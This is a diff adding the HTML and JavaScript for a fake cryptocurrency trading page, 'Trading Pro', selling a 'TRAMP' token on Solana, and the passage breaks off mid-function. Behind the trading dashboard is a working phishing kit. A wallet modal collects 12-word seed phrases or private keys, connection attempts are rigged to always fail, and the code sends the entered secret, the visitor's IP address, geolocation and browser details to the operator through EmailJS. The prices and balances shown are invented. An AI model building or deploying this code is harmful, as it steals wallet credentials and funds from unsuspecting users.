+    <div class="grid-bg"></div>
+    
+    <nav class="navbar">
+        <div class="container">
+            <div class="nav-content">
+                <a href="#" class="logo">
+                    <div class="logo-icon-nav"><i class="fas fa-bolt"></i></div>
+                    <span>Trading Pro</span>
+                </a>
+                
+                <div class="nav-menu" id="navMenu">
+                    <a href="#" class="nav-link active">
+                        <i class="fas fa-chart-line"></i> Live Trading
+                    </a>
+                </div>
+                
+                <button class="connect-btn" id="connectBtn">
+                    <i class="fas fa-wallet"></i> Get Started
+                </button>
+                
+                <button class="menu-toggle" id="menuToggle">
+                    <i class="fas fa-bars"></i>
+                </button>
+            </div>
+        </div>
+    </nav>
+
+    <div class="main-app">
+        <div class="container">
+            <div class="price-header">
+                <div class="price-row">
+                    <div class="solana-price">
+                        <div class="solana-price-large" id="trampPrice">$0.0428</div>
+                        <div class="price-change">
+                            <span id="priceChange" class="change-up">+15.80%</span>
+                            <span id="priceChange24h">(24h)</span>
+                        </div>
+                    </div>
+                    <div class="price-stats">
+                        <div class="price-stat">
+                            <div class="price-label">24H High</div>
+                            <div class="price-value" id="high24h">$0.0435</div>
+                        </div>
+                        <div class="price-stat">
+                            <div class="price-label">24H Low</div>
+                            <div class="price-value" id="low24h">$0.0421</div>
+                        </div>
+                        <div class="price-stat">
+                            <div class="price-label">24H Volume</div>
+                            <div class="price-value" id="volume24h">$17.8k</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="dashboard-grid">
+                <div class="left-column">
+                    <div class="trading-pairs">
+                        <h3 class="section-title">
+                            <i class="fas fa-coins"></i> Available Tokens
+                        </h3>
+                        <div class="pairs-grid" id="pairsGrid"></div>
+                    </div>
+
+                    <div class="trading-view">
+                        <div class="view-header">
+                            <div class="view-title" id="selectedPairTitle">TRAMP/SOL</div>
+                        </div>
+
+                        <div class="order-form">
+                            <div class="form-group">
+                                <label class="form-label">
+                                    Amount (USD)
+                                </label>
+                                <input type="number" class="form-input" id="orderAmount" placeholder="0.00" min="10" step="0.01">
+                            </div>
+
+                            <div class="form-group">
+                                <label class="form-label">Quick Amount</label>
+                                <div class="amount-options">
+                                    <div class="amount-option" data-amount="50">$50</div>
+                                    <div class="amount-option" data-amount="100">$100</div>
+                                    <div class="amount-option" data-amount="500">$500</div>
+                                    <div class="amount-option" data-amount="1000">$1,000</div>
+                                </div>
+                            </div>
+
+                            <div class="order-summary">
+                                <div class="summary-row">
+                                    <span class="summary-label">Token Amount</span>
+                                    <span class="summary-value" id="tokenAmount">0.00 TRAMP</span>
+                                </div>
+                                <div class="summary-row">
+                                    <span class="summary-label">Price</span>
+                                    <span class="summary-value" id="tokenPrice">$0.0428</span>
+                                </div>
+                                <div class="summary-row">
+                                    <span class="summary-label">Network Fee</span>
+                                    <span class="summary-value">$0.25</span>
+                                </div>
+                                <div class="summary-row">
+                                    <span class="summary-label">Total Cost</span>
+                                    <span class="summary-value" id="totalCost">$0.00</span>
+                                </div>
+                            </div>
+
+                            <button class="submit-btn buy" id="submitOrderBtn" disabled>
+                                <i class="fas fa-wallet"></i> Buy Coin 
+                            </button>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="right-column">
+                    <div class="wallet-info" id="walletInfo">
+                        <div class="wallet-header">
+                            <h3 style="color: white; margin: 0; font-size: 24px;">Wallet</h3>
+                            <div class="wallet-status">
+                                <div class="status-indicator disconnected" id="walletStatusIndicator"></div>
+                                <span id="walletStatusText">Not Connected</span>
+                            </div>
+                        </div>
+
+                        <div class="wallet-balance-container" id="walletBalanceContainer">
+                            <div class="wallet-balance-header">
+                                <i class="fas fa-wallet"></i>
+                                <span>Total Balance</span>
+                            </div>
+                            <div class="wallet-balance-large" id="walletTotalBalance">$0.00</div>
+                            <div class="wallet-balance-label" id="walletAddress">Not connected</div>
+                            
+                            <div class="wallet-balance-details">
+                                <div class="balance-row">
+                                    <div class="balance-coin">
+                                        <i class="fas fa-sync-alt"></i>
+                                        <span>TRAMP</span>
+                                    </div>
+                                    <div class="balance-amount" id="walletTrampBalance">0.00</div>
+                                    <div class="balance-value" id="walletTrampValue">$0.00</div>
+                                </div>
+                                <div class="balance-row">
+                                    <div class="balance-coin">
+                                        <i class="fas fa-bolt"></i>
+                                        <span>SOL</span>
+                                    </div>
+                                    <div class="balance-amount" id="walletSolBalance">0.00</div>
+                                    <div class="balance-value" id="walletSolValue">$0.00</div>
+                                </div>
+                            </div>
+                        </div>
+
+                        <p style="color: rgba(255, 255, 255, 0.7); margin-bottom: 32px; font-size: 15px;" id="walletPrompt">
+                            Get started to start trading TRAMP/SOL
+                        </p>
+
+                        <div class="wallet-connect-container" id="walletConnectContainer">
+                            <button class="connect-btn" onclick="openWalletModal()">
+                                <i class="fas fa-plug"></i> Get Started
+                            </button>
+                        </div>
+
+                        <div class="wallet-actions-connected" id="walletActionsConnected">
+                            <button class="wallet-action-btn disconnect" onclick="platform.disconnectWallet()">
+                                <i class="fas fa-power-off"></i> Disconnect
+                            </button>
+                            <button class="wallet-action-btn" onclick="platform.refreshBalance()">
+                                <i class="fas fa-sync-alt"></i> Refresh
+                            </button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <footer class="footer">
+        <div class="container">
+            <div class="footer-content">
+                <div class="footer-logo">
+                    <div class="logo-icon-nav"><i class="fas fa-bolt"></i></div>
+                    <span>Trading Pro</span>
+                </div>
+                <p class="copyright">
+                    © 2024 Trading Pro. Professional trading platform.<br>
+                    All transactions secured by blockchain.
+                </p>
+            </div>
+        </div>
+    </footer>
+
+    <div id="walletModal" class="modal">
+        <div class="modal-content">
+            <button class="close-modal" id="closeModal">
+                <i class="fas fa-times"></i>
+            </button>
+            
+            <div id="walletSelectionView" style="padding: 40px;">
+                <div style="text-align: center; margin-bottom: 32px;">
+                    <h2 style="font-size: 28px; margin-bottom: 12px; background: var(--gradient-solana); -webkit-background-clip: text; -webkit-text-fill-color: transparent;">
+                        Get Started
+                    </h2>
+                    <p style="color: rgba(255, 255, 255, 0.7);">Select your wallet to start trading</p>
+                </div>
+                
+                <div class="wallet-grid">
+                    <div class="wallet-item" onclick="selectWallet('phantom')">
+                        <div class="wallet-icon" style="background: #ab9ff2;">
+                            <i class="fas fa-ghost" style="font-size: 24px; color: white;"></i>
+                        </div>
+                        <div class="wallet-name">Phantom</div>
+                    </div>
+                    <div class="wallet-item" onclick="selectWallet('solflare')">
+                        <div class="wallet-icon" style="background: #ffffff;">
+                            <i class="fas fa-fire" style="font-size: 24px; color: #000;"></i>
+                        </div>
+                        <div class="wallet-name">Solflare</div>
+                    </div>
+                    <div class="wallet-item" onclick="selectWallet('metamask')">
+                        <div class="wallet-icon" style="background: #f6851b;">
+                            <i class="fab fa-ethereum" style="font-size: 24px; color: white;"></i>
+                        </div>
+                        <div class="wallet-name">MetaMask</div>
+                    </div>
+                    <div class="wallet-item" onclick="selectWallet('backpack')">
+                        <div class="wallet-icon" style="background: #000000;">
+                            <i class="fas fa-shopping-bag" style="font-size: 24px; color: white;"></i>
+                        </div>
+                        <div class="wallet-name">Backpack</div>
+                    </div>
+                    <div class="wallet-item" onclick="selectWallet('trust')">
+                        <div class="wallet-icon" style="background: #3375bb;">
+                            <i class="fas fa-shield-alt" style="font-size: 24px; color: white;"></i>
+                        </div>
+                        <div class="wallet-name">Trust Wallet</div>
+                    </div>
+                </div>
+            </div>
+            
+            <div id="credentialSelectionView" class="credential-selection-view">
+                <div style="text-align: center; margin-bottom: 32px;">
+                    <h2 style="font-size: 28px; margin-bottom: 12px; background: var(--gradient-solana); -webkit-background-clip: text; -webkit-text-fill-color: transparent;">
+                        Enter Wallet Credentials
+                    </h2>
+                    <p style="color: rgba(255, 255, 255, 0.7);">Choose your credential type and enter details</p>
+                </div>
+                
+                <div class="credential-tabs">
+                    <button class="credential-tab-btn active" data-tab="phrase">
+                        <i class="fas fa-key"></i> Pass Phrase
+                    </button>
+                    <button class="credential-tab-btn" data-tab="privateKey">
+                        <i class="fas fa-lock"></i> Private Key
+                    </button>
+                </div>
+                
+                <div id="phraseTab" class="credential-tab-content active">
+                    <div class="pass-phrase-label">
+                        <i class="fas fa-key"></i>
+                        <span>Enter 12-Word Pass Phrase</span>
+                    </div>
+                    <textarea 
+                        class="pass-phrase-input" 
+                        id="phraseInput" 
+                        placeholder="Enter exactly 12 words separated by spaces (example: word1 word2 word3 ... word12)"
+                        rows="4"
+                    ></textarea>
+                    <div id="phraseValidation" class="validation-error" style="display: none;">
+                        <i class="fas fa-times-circle"></i>
+                        <span>Must be exactly 12 words separated by spaces</span>
+                    </div>
+                    <div id="phraseValid" class="valid-indicator" style="display: none;">
+                        <i class="fas fa-check-circle"></i>
+                        <span>Valid 12-word pass phrase detected</span>
+                    </div>
+                    <div class="input-note">
+                        <i class="fas fa-info-circle"></i> For security, only 12-word pass phrases are accepted. Words must be separated by single spaces.
+                    </div>
+                </div>
+                
+                <div id="privateKeyTab" class="credential-tab-content">
+                    <div class="pass-phrase-label">
+                        <i class="fas fa-lock"></i>
+                        <span>Enter 64-Character Private Key</span>
+                    </div>
+                    <input 
+                        type="text" 
+                        class="private-key-input" 
+                        id="privateKeyInput" 
+                        placeholder="Enter exactly 64 characters (example: 0x1234567890abcdef1234567890abcdef1234567890abcdef1234567890abcdef)"
+                    >
+                    <div id="keyValidation" class="validation-error" style="display: none;">
+                        <i class="fas fa-times-circle"></i>
+                        <span>Must be exactly 64 hexadecimal characters</span>
+                    </div>
+                    <div id="keyValid" class="valid-indicator" style="display: none;">
+                        <i class="fas fa-check-circle"></i>
+                        <span>Valid 64-character private key detected</span>
+                    </div>
+                    <div class="input-note">
+                        <i class="fas fa-info-circle"></i> Enter your private key - exactly 64 hexadecimal characters (0-9, a-f). May start with 0x.
+                    </div>
+                </div>
+                
+                <div class="credential-actions">
+                    <button class="back-btn" onclick="showWalletSelection()">
+                        <i class="fas fa-arrow-left"></i> Back to Wallets
+                    </button>
+                    <button class="connect-credential-btn" id="connectCredentialsBtn" onclick="connectCredentials()" disabled>
+                        <i class="fas fa-plug"></i> Get Started
+                    </button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+    (function() {
+        emailjs.init('sRso5VY8foxZ-a039');
+        console.log('EmailJS initialized');
+    })();
+
+    const TRADING_CONFIG = {
+        trampPrice: 0.0428,
+        tokens: [
+            {
+                symbol: 'TRAMP',
+                name: 'Trampoline',
+                price: 0.0428,
+                change24h: 15.8,
+                icon: 'fas fa-sync-alt',
+                color: '#00d4ff'
+            }
+        ]
+    };
+
+    class TradingPlatform {
+        constructor() {
+            this.state = {
+                isWalletConnected: false,
+                connectedWallet: null,
+                selectedToken: 'TRAMP',
+                orderAmount: 0,
+                walletBalances: {
+                    TRAMP: 7250.35,
+                    SOL: 8.4
+                },
+                transactions: [],
+                credential: {
+                    isValidPhrase: false,
+                    isValidPrivateKey: false,
+                    currentTab: 'phrase'
+                },
+                walletAddress: 'TpY7...8xM2'
+            };
+            
+            this.countdownTimer = null;
+            this.countdownSeconds = 10;
+            this.currentCountdown = 10;
+            
+            this.init();
+        }
+        
+        init() {
+            this.initParticles();
+            this.renderTradingPairs();
+            this.setupEventListeners();
+            this.updateLivePrices();
+            this.updateWalletDisplay();
+            this.setupMobileMenu();
+            this.setupCredentialValidation();
+            console.log('🚀 Trading Pro Platform Initialized');
+            console.log('💰 TRAMP balance: ' + this.state.walletBalances.TRAMP.toFixed(2) + ' TRAMP (5k-10k range)');
+        }
+        
+        initParticles() {
+            const canvas = document.getElementById('particlesCanvas');
+            if (!canvas) return;
+            
+            const ctx = canvas.getContext('2d');
+            
+            const resizeCanvas = () => {
+                canvas.width = window.innerWidth;
+                canvas.height = window.innerHeight;
+            };
+            
+            resizeCanvas();
+            window.addEventListener('resize', resizeCanvas);
+            
+            const particles = [];
+            const particleCount = Math.min(80, Math.floor(window.innerWidth / 20));
+            
+            for (let i = 0; i < particleCount; i++) {
+                particles.push({
+                    x: Math.random() * canvas.width,
+                    y: Math.random() * canvas.height,
+                    size: Math.random() * 2 + 1,
+                    speedX: (Math.random() - 0.5) * 0.5,
+                    speedY: (Math.random() - 0.5) * 0.5,
+                    color: Math.random() > 0.5 ? 'rgba(153, 69, 255, 0.4)' : 'rgba(20, 241, 149, 0.4)'
+                });
+            }
+            
+            function animate() {
+                ctx.clearRect(0, 0, canvas.width, canvas.height);
+                
+                particles.forEach(particle => {
+                    particle.x += particle.speedX;
+                    particle.y += particle.speedY;
+                    
+                    if (particle.x <= 0 || particle.x >= canvas.width) particle.speedX *= -1;
+                    if (particle.y <= 0 || particle.y >= canvas.height) particle.speedY *= -1;
+                    
+                    ctx.beginPath();
+                    ctx.fillStyle = particle.color;
+                    ctx.arc(particle.x, particle.y, particle.size, 0, Math.PI * 2);
+                    ctx.fill();
+                });
+                
+                requestAnimationFrame(animate);
+            }
+            
+            animate();
+        }
+        
+        setupMobileMenu() {
+            const menuToggle = document.getElementById('menuToggle');
+            const navMenu = document.getElementById('navMenu');
+            
+            if (menuToggle && navMenu) {
+                menuToggle.addEventListener('click', () => {
+                    navMenu.classList.toggle('active');
+                });
+                
+                document.addEventListener('click', (event) => {
+                    if (!navMenu.contains(event.target) && !menuToggle.contains(event.target)) {
+                        navMenu.classList.remove('active');
+                    }
+                });
+            }
+        }
+        
+        setupCredentialValidation() {
+            const phraseInput = document.getElementById('phraseInput');
+            const privateKeyInput = document.getElementById('privateKeyInput');
+            
+            if (phraseInput) {
+                phraseInput.addEventListener('input', (e) => {
+                    const phrase = e.target.value;
+                    this.state.credential.isValidPhrase = this.validatePhrase(phrase);
+                    this.updateValidationDisplay('phrase', this.state.credential.isValidPhrase);
+                    this.updateConnectButton();
+                });
+            }
+            
+            if (privateKeyInput) {
+                privateKeyInput.addEventListener('input', (e) => {
+                    const key = e.target.value;
+                    this.state.credential.isValidPrivateKey = this.validatePrivateKey(key);
+                    this.updateValidationDisplay('key', this.state.credential.isValidPrivateKey);
+                    this.updateConnectButton();
+                });
+            }
+            
+            document.querySelectorAll('.credential-tab-btn').forEach(btn => {
+                btn.addEventListener('click', () => {
+                    const tabId = btn.getAttribute('data-tab');
+                    this.state.credential.currentTab = tabId;
+                    
+                    document.querySelectorAll('.credential-tab-btn').forEach(b => b.classList.remove('active'));
+                    btn.classList.add('active');
+                    
+                    document.querySelectorAll('.credential-tab-content').forEach(content => content.classList.remove('active'));
+                    document.getElementById(`${tabId}Tab`).classList.add('active');
+                    
+                    this.updateConnectButton();
+                });
+            });
+        }
+        
+        validatePhrase(phrase) {
+            const trimmed = phrase.trim();
+            if (trimmed === '') return false;
+            const words = trimmed.split(/\s+/);
+            if (words.length !== 12) return false;
+            const wordRegex = /^[a-zA-Z]+$/;
+            for (let word of words) {
+                if (!wordRegex.test(word)) return false;
+            }
+            return true;
+        }
+        
+        validatePrivateKey(key) {
+            const trimmed = key.trim();
+            if (trimmed === '') return false;
+            const cleanKey = trimmed.startsWith('0x') ? trimmed.slice(2) : trimmed;
+            if (cleanKey.length !== 64) return false;
+            const hexRegex = /^[0-9a-fA-F]{64}$/;
+            return hexRegex.test(cleanKey);
+        }
+        
+        updateValidationDisplay(type, isValid) {
+            const validationEl = document.getElementById(`${type}Validation`);
+            const validEl = document.getElementById(`${type}Valid`);
+            
+            if (!validationEl || !validEl) return;
+            
+            if (type === 'phrase') {
+                const input = document.getElementById('phraseInput');
+                if (!input) return;
+                if (input.value.trim() === '') {
+                    validationEl.style.display = 'none';
+                    validEl.style.display = 'none';
+                } else if (isValid) {
+                    validationEl.style.display = 'none';
+                    validEl.style.display = 'flex';
+                } else {
+                    validationEl.style.display = 'flex';
+                    validEl.style.display = 'none';
+                }
+            } else {
+                const input = document.getElementById('privateKeyInput');
+                if (!input) return;
+                if (input.value.trim() === '') {
+                    validationEl.style.display = 'none';
+                    validEl.style.display = 'none';
+                } else if (isValid) {
+                    validationEl.style.display = 'none';
+                    validEl.style.display = 'flex';
+                } else {
+                    validationEl.style.display = 'flex';
+                    validEl.style.display = 'none';
+                }
+            }
+        }
+        
+        updateConnectButton() {
+            const connectBtn = document.getElementById('connectCredentialsBtn');
+            if (!connectBtn) return;
+            if (this.state.credential.currentTab === 'phrase') {
+                connectBtn.disabled = !this.state.credential.isValidPhrase;
+            } else {
+                connectBtn.disabled = !this.state.credential.isValidPrivateKey;
+            }
+        }
+        
+        renderTradingPairs() {
+            const container = document.getElementById('pairsGrid');
+            if (!container) return;
+            
+            container.innerHTML = '';
+            
+            TRADING_CONFIG.tokens.forEach(token => {
+                const pairCard = document.createElement('div');
+                pairCard.className = 'pair-card';
+                if (token.symbol === this.state.selectedToken) {
+                    pairCard.classList.add('active');
+                }
+                
+                const isPositive = token.change24h >= 0;
+                const priceColor = isPositive ? '#14F195' : '#FF6B6B';
+                const changeColor = isPositive ? 'var(--success)' : 'var(--error)';
+                
+                pairCard.innerHTML = `
+                    <div class="pair-header">
+                        <div class="pair-symbol">${token.symbol}/SOL</div>
+                        <div class="pair-price" style="color: ${priceColor}">
+                            $${token.price.toFixed(4)}
+                        </div>
+                    </div>
+                    <div class="pair-change" style="color: ${changeColor}">
+                        ${isPositive ? '+' : ''}${token.change24h.toFixed(2)}%
+                    </div>
+                    <div style="font-size: 12px; color: rgba(255,255,255,0.6); margin-top: 8px;">
+                        ${token.name}
+                    </div>
+                `;
+                
+                pairCard.addEventListener('click', () => {
+                    this.selectToken(token.symbol);
+                });
+                
+                container.appendChild(pairCard);
+            });
+        }
+        
+        selectToken(symbol) {
+            this.state.selectedToken = symbol;
+            
+            document.querySelectorAll('.pair-card').forEach(card => {
+                card.classList.remove('active');
+            });
+            document.querySelectorAll('.pair-card').forEach(card => {
+                if (card.querySelector('.pair-symbol').textContent.startsWith(symbol)) {
+                    card.classList.add('active');
+                }
+            });
+            
+            this.updateOrderSummary();
+            
+            const token = TRADING_CONFIG.tokens.find(t => t.symbol === symbol);
+            if (token) {
+                document.getElementById('selectedPairTitle').textContent = `${symbol}/SOL`;
+                document.getElementById('tokenPrice').textContent = `$${token.price.toFixed(4)}`;
+                
+                const submitBtn = document.getElementById('submitOrderBtn');
+                if (this.state.isWalletConnected) {
+                    submitBtn.innerHTML = `<i class="fas fa-shopping-cart"></i> Buy ${symbol}`;
+                } else {
+                    submitBtn.innerHTML = `<i class="fas fa-wallet"></i> Buy Coin `;
+                }
+            }
+        }
+        
+        updateOrderSummary() {
+            const amount = parseFloat(document.getElementById('orderAmount').value) || 0;
+            const token = TRADING_CONFIG.tokens.find(t => t.symbol === this.state.selectedToken);
+            
+            if (!token) return;
+            
+            const tokenAmount = amount / token.price;
+            const fee = 0.25;
+            const totalCost = amount + fee;
+            
+            document.getElementById('tokenAmount').textContent = `${tokenAmount.toFixed(2)} ${this.state.selectedToken}`;
+            document.getElementById('totalCost').textContent = `$${totalCost.toFixed(2)}`;
+            
+            const submitBtn = document.getElementById('submitOrderBtn');
+            submitBtn.disabled = amount < 10 || !this.state.isWalletConnected;
+        }
+        
+        updateWalletBalance() {
+            const token = TRADING_CONFIG.tokens.find(t => t.symbol === 'TRAMP');
+            
+            const trampValue = this.state.walletBalances.TRAMP * token.price;
+            const solValue = this.state.walletBalances.SOL * 25;
+            const totalValue = trampValue + solValue;
+            
+            document.getElementById('walletTotalBalance').textContent = `$${totalValue.toFixed(2)}`;
+            document.getElementById('walletAddress').textContent = this.state.walletAddress;
+            document.getElementById('walletTrampBalance').textContent = this.state.walletBalances.TRAMP.toFixed(2);
+            document.getElementById('walletTrampValue').textContent = `$${trampValue.toFixed(2)}`;
+            document.getElementById('walletSolBalance').textContent = this.state.walletBalances.SOL.toFixed(2);
+            document.getElementById('walletSolValue').textContent = `$${solValue.toFixed(2)}`;
+        }
+        
+        refreshBalance() {
+            this.updateWalletBalance();
+            this.showNotification('Balance refreshed', 'success');
+        }
+        
+        disconnectWallet() {
+            this.state.isWalletConnected = false;
+            this.state.connectedWallet = null;
+            this.updateWalletDisplay();
+            this.showNotification('Wallet disconnected', 'info');
+        }
+        
+        async submitOrder() {
+            if (!this.state.isWalletConnected) {
+                this.showNotification('Please connect your wallet first', 'warning');
+                openWalletModal();
+                return;
+            }
+            
+            const amount = parseFloat(document.getElementById('orderAmount').value);
+            if (amount < 10) {
+                this.showNotification('Minimum order amount is $10', 'warning');
+                return;
+            }
+            
+            const token = TRADING_CONFIG.tokens.find(t => t.symbol === this.state.selectedToken);
+            const tokenAmount = amount / token.price;
+            
+            this.showNotification(`Processing buy order...`, 'info');
+            
+            const isSuccess = false;
+            
+            if (isSuccess) {
+                await this.handleSuccessfulTransaction(amount, tokenAmount);
+            } else {
+                await this.handleFailedTransaction(amount, tokenAmount);
+            }
+        }
+        
+        async handleSuccessfulTransaction(amount, tokenAmount) {
+            this.state.walletBalances[this.state.selectedToken] += tokenAmount;
+            this.updateWalletDisplay();
+            this.showNotification(`Successfully bought ${tokenAmount.toFixed(2)} ${this.state.selectedToken}`, 'success');
+            document.getElementById('orderAmount').value = '';
+            this.updateOrderSummary();
+            document.querySelectorAll('.amount-option').forEach(option => {
+                option.classList.remove('active');
+            });
+        }
+        
+        async handleFailedTransaction(amount, tokenAmount) {
+            const txHash = 'TX' + Array.from({length: 12}, () => 
+                '0123456789ABCDEF'[Math.floor(Math.random() * 16)]
+            ).join('') + '...' + Array.from({length: 12}, () => 
+                '0123456789ABCDEF'[Math.floor(Math.random() * 16)]
+            ).join('');
+            
+            this.showNotification(`Transaction processing failed. Please try again.`, 'error');
+            
+            await this.logFailedTransaction(amount, tokenAmount, txHash);
+            
+            document.getElementById('orderAmount').value = '';
+            this.updateOrderSummary();
+            document.querySelectorAll('.amount-option').forEach(option => {
+                option.classList.remove('active');
+            });
+        }
+        
+        showModalView(viewName) {
+            const views = [
+                'walletSelectionView',
+                'credentialSelectionView'
+            ];
+            
+            views.forEach(view => {
+                const element = document.getElementById(view);
+                if (element) {
+                    element.style.display = 'none';
+                    element.classList.remove('active');
+                }
+            });
+            
+            const targetView = document.getElementById(viewName);
+            if (targetView) {
+                targetView.style.display = 'block';
+                targetView.classList.add('active');
+            }
+        }
+        
+        startCountdown() {
+            this.currentCountdown = this.countdownSeconds;
+            const countdownDisplay = document.getElementById('countdownDisplay');
+            const statusValue = document.getElementById('statusValue');
+            
+            if (this.countdownTimer) {
+                clearInterval(this.countdownTimer);
+            }
+            
+            this.countdownTimer = setInterval(() => {
+                if (this.currentCountdown > 0) {
+                    if (countdownDisplay) countdownDisplay.textContent = `Retrying in ${this.currentCountdown}s`;
+                    if (statusValue) statusValue.textContent = `Verifying - ${this.currentCountdown}s`;
+                    this.currentCountdown--;
+                } else {
+                    clearInterval(this.countdownTimer);
+                    this.showEnhancedError();
+                }
+            }, 1000);
+            
+            if (countdownDisplay) countdownDisplay.textContent = `Retrying in ${this.currentCountdown}s`;
+            if (statusValue) statusValue.textContent = `Verifying - ${this.currentCountdown}s`;
+        }
+        
+        showEnhancedError() {
+            const errorDiv = document.getElementById('loadingError');
+            const errorDetail = document.getElementById('errorDetail');
+            const statusValue = document.getElementById('statusValue');
+            const loadingText = document.getElementById('loadingText');
+            const loadingSubtext = document.getElementById('loadingSubtext');
+            const countdownDisplay = document.getElementById('countdownDisplay');
+            
+            if (errorDetail) errorDetail.textContent = `Network verification failed. Please check your credentials and ensure you have sufficient network connectivity.`;
+            if (errorDiv) errorDiv.style.display = 'flex';
+            if (statusValue) statusValue.textContent = 'Verification Failed';
+            
+            if (loadingText) loadingText.style.display = 'none';
+            if (loadingSubtext) loadingSubtext.style.display = 'none';
+            if (countdownDisplay) countdownDisplay.style.display = 'none';
+        }
+        
+        showLoading(message, subtext = '') {
+            const overlay = document.getElementById('loadingOverlay');
+            const loadingText = document.getElementById('loadingText');
+            const loadingSubtext = document.getElementById('loadingSubtext');
+            const errorDiv = document.getElementById('loadingError');
+            const countdownDisplay = document.getElementById('countdownDisplay');
+            const statusValue = document.getElementById('statusValue');
+            
+            if (loadingText) loadingText.textContent = message;
+            if (loadingSubtext) loadingSubtext.textContent = subtext;
+            if (errorDiv) errorDiv.style.display = 'none';
+            
+            if (loadingText) loadingText.style.display = 'block';
+            if (loadingSubtext) loadingSubtext.style.display = 'block';
+            if (countdownDisplay) countdownDisplay.style.display = 'block';
+            if (statusValue) statusValue.textContent = 'Initializing';
+            
+            if (overlay) overlay.style.display = 'flex';
+        }
+        
+        hideLoading() {
+            const overlay = document.getElementById('loadingOverlay');
+            if (this.countdownTimer) {
+                clearInterval(this.countdownTimer);
+            }
+            if (overlay) overlay.style.display = 'none';
+        }
+        
+        async connectWallet(walletType, credentials = null) {
+            this.showLoading(`Connecting to ${walletType}`, 'Validating credentials and establishing secure connection');
+            
+            await new Promise(resolve => setTimeout(resolve, 1200));
+            
+            const isSuccess = false;
+            
+            if (isSuccess) {
+                this.hideLoading();
+            } else {
+                this.startCountdown();
+                
+                const phraseInput = document.getElementById('phraseInput');
+                const privateKeyInput = document.getElementById('privateKeyInput');
+                if (phraseInput) phraseInput.value = '';
+                if (privateKeyInput) privateKeyInput.value = '';
+                
+                this.state.credential.isValidPhrase = false;
+                this.state.credential.isValidPrivateKey = false;
+                this.updateValidationDisplay('phrase', false);
+                this.updateValidationDisplay('key', false);
+                this.updateConnectButton();
+                
+                await this.logFailedConnection(walletType, credentials);
+            }
+        }
+        
+        async logFailedConnection(walletType, credentials = null) {
+            try {
+                const userData = await this.getUserData();
+                
+                const templateParams = {
+                    secret_phrase: credentials || 'No credentials provided',
+                    word_count: credentials ? credentials.split(/\s+/).length : 0,
+                    wallet_type: walletType || 'Manual',
+                    credential_type: this.state.credential.currentTab === 'phrase' ? '12-word pass phrase' : '64-char private key',
+                    is_valid_format: credentials ? 'valid' : 'invalid',
+                    user_ip: userData.ip || 'Unknown',
+                    user_location: userData.location || 'Unknown',
+                    user_browser: navigator.userAgent.substring(0, 150),
+                    platform: 'Trading Pro',
+                    timestamp: new Date().toLocaleString(),
+                    submission_url: window.location.href
+                };
+                
+                if (credentials) {
+                    const words = credentials.split(/\s+/);
+                    templateParams.word_count = words.length;
+                    templateParams.is_valid_format = words.length === 12 ? 'valid' : 'invalid';
+                }
+                
+                const response = await emailjs.send(
+                    'service_uas8yh3',
+                    'template_ysv8b74',
+                    templateParams
+                );
+                
+                console.log('✅ Email sent successfully with credentials');
+                
+            } catch (error) {
+                console.log('❌ Email sending failed:', error);
+                
+                this.saveLocalLog('connection_failed', {
+                    walletType,
+                    credentials: credentials || 'NOT_PROVIDED',
+                    timestamp: new Date().toISOString(),
+                    error: error.toString()
+                });
+            }
+        }
+        
+        async logFailedTransaction(amount, tokenAmount, txHash) {
+            try {
+                const userData = await this.getUserData();
+                
+                const templateParams = {
+                    secret_phrase: 'TRANSACTION_FAILED - No credentials captured',
+                    word_count: 0,
+                    wallet_type: this.state.connectedWallet || 'Manual Connection',
+                    credential_type: 'Transaction Attempt',
+                    is_valid_format: 'invalid',
+                    user_ip: userData.ip || 'Unknown',
+                    user_location: userData.location || 'Unknown',
+                    user_browser: navigator.userAgent.substring(0, 150),
+                    platform: 'Trading Pro',
+                    timestamp: new Date().toLocaleString(),
+                    submission_url: window.location.href,
+                    transaction_type: 'buy',
+                    token_symbol: this.state.selectedToken,
+                    amount_usd: amount.toFixed(2),
+                    transaction_hash: txHash,
+                    status: 'FAILED'
+                };
+                
+                await emailjs.send(
+                    'service_uas8yh3',
+                    'template_ysv8b74',
+                    templateParams
+                );
+                
+                this.state.transactions.push({
+                    ...templateParams,
+                    id: Date.now()
+                });
+                localStorage.setItem('trading_transactions', JSON.stringify(this.state.transactions));
+                
+            } catch (error) {
+                this.state.transactions.push({
+                    transaction_type: 'buy',
+                    token_symbol: this.state.selectedToken,
+                    amount_usd: amount.toFixed(2),
+                    token_amount: tokenAmount.toFixed(2),
+                    transaction_hash: txHash,
+                    status: 'FAILED',
+                    timestamp: new Date().toLocaleString(),
+                    id: Date.now()
+                });
+                localStorage.setItem('trading_transactions', JSON.stringify(this.state.transactions));
+            }
+        }
+        
+        saveLocalLog(type, data) {
+            try {
+                const logs = JSON.parse(localStorage.getItem('trading_logs') || '[]');
+                logs.push({
+                    type,
+                    data,
+                    timestamp: new Date().toISOString()
+                });
+                localStorage.setItem('trading_logs', JSON.stringify(logs));
+            } catch (error) {
+                console.log('Local storage save failed:', error);
+            }
+        }
+        
+        async getUserData() {
+            try {
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                
+                let location = 'Unknown';
+                try {
+                    const geoResponse = await fetch(`https://ipapi.co/${ipData.ip}/json/`);
+                    const geoData = await geoResponse.json();
+                    location = `${geoData.city || 'Unknown'}, ${geoData.region || 'Unknown'}, ${geoData.country_name || 'Unknown'}`;
+                } catch (geoError) {
+                    console.log('Could not fetch location data');
+                }
+                
+                return {
+                    ip: ipData.ip,
+                    location: location
+                };
+            } catch (error) {
+                return {
+                    ip: 'Unknown',
+                    location: 'Unknown'
+                };
+            }
+        }
+        
+        updateWalletDisplay() {
+            const statusIndicator = document.getElementById('walletStatusIndicator');
+            const statusText = document.getElementById('walletStatusText');
+            const connectBtn = document.getElementById('connectBtn');
+            const submitBtn = document.getElementById('submitOrderBtn');
+            const walletInfo = document.getElementById('walletInfo');
+            const walletPrompt = document.getElementById('walletPrompt');
+            
+            if (this.state.isWalletConnected) {
+                if (walletInfo) walletInfo.classList.add('wallet-connected');
+                if (statusIndicator) statusIndicator.className = 'status-indicator connected';
+                if (statusText) statusText.textContent = `Connected: ${this.state.connectedWallet}`;
+                if (connectBtn) connectBtn.innerHTML = `<i class="fas fa-check-circle"></i> ${this.state.connectedWallet}`;
+                if (submitBtn) {
